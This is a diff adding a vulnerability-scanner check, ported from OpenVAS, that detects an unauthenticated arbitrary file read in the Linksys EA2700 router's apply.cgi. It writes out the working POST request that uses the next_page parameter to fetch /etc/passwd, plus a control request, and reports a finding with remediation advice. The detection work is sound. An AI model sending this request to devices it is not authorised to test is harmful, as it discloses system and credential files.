@@ -1,0 +1,102 @@
+# Cisco Linksys EA2700 — arbitrary file read through apply.cgi (next_page parameter)
+#
+# apply.cgi of the Linksys EA2700 router firmware up to 1.0.12.128947 serves the file named by the next_page
+# parameter of a gozila_cgi request, without any login, so any file of the device can be read.
+#
+# Detection (QoD 75, read-only): GET / must carry the product name EA2700 in its response headers; then POST
+# /apply.cgi with submit_button=Wireless_Basic&change_action=gozila_cgi&next_page=/etc/passwd must return a
+# passwd line (root:...:0:0), while the same request for a random non-existent file name returns none.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_linksys_ea2700_59054.nasl (GPL-2.0-only).
+# Improvement over the NASL: a control request for a random missing file filters out servers that return the
+# same text for any request.
+uid: ac020fbb-c598-448f-b635-9fa4e9354aec
+name: "Linksys EA2700 apply.cgi next_page arbitrary file read"
+description: |
+  The apply.cgi script of the Linksys EA2700 router firmware up to 1.0.12.128947 returns the file named by the
+  next_page parameter of a gozila_cgi request without requiring a login, which discloses any file of the
+  device.
+
+  This check first confirms the product name EA2700 in the response headers of the web interface, then posts
+  a gozila_cgi request for /etc/passwd and reports the issue when the reply holds a passwd line while a
+  request for a random non-existent file holds none. Nothing is written to the target.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [linksys, ea2700, router, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# Source: OpenVAS/Greenbone NASL 2013/gb_linksys_ea2700_59054.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      let m = "noctis" + rand_hex(6);
+      let body = |f| "submit_button=Wireless_Basic&change_action=gozila_cgi&next_page=/" + f;
+      let post = |f| "POST /apply.cgi HTTP/1.0\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: " + body.call(f).len() + "\r\n\r\n" + body.call(f);
+      #{ passwd_req: post.call("etc/passwd"), ctl_req: post.call("etc/" + m) }
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {connected: false, banner: ""}
+
+  - id: init-passwd
+    action: set_var
+    var_name: passwd
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: gate
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET / HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: page
+
+  - id: read-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{sc.passwd_req}}"
+    timeout_secs: 10
+    condition: "page.connected && type_of(page.banner) == \"string\" && stridx(page.banner, \"EA2700\") >= 0"
+    store_as: passwd
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{sc.ctl_req}}"
+    timeout_secs: 10
+    condition: "page.connected && type_of(page.banner) == \"string\" && stridx(page.banner, \"EA2700\") >= 0"
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      let txt = |r| if r.connected && type_of(r.banner) == "string" { r.banner } else { "" };
+      let hit = |b| ereg("root:.*:0:0", b);
+      #{ ok: stridx(txt.call(page), "EA2700") >= 0 && ctl.connected && hit.call(txt.call(passwd)) && !hit.call(txt.call(ctl)) }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Linksys EA2700 apply.cgi arbitrary file read"
+        description: "A POST request to apply.cgi with a gozila_cgi action and a next_page value of /etc/passwd returned the content of the file, while a request for a random non-existent file returned nothing of the kind: any file of the router can be read without logging in."
+        remediation: "Upgrade the Linksys EA2700 firmware to a release later than 1.0.12.128947 and do not expose the web interface to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST /apply.cgi with next_page=/etc/passwd returned passwd content; a random non-existent file did not"
+      stop: true
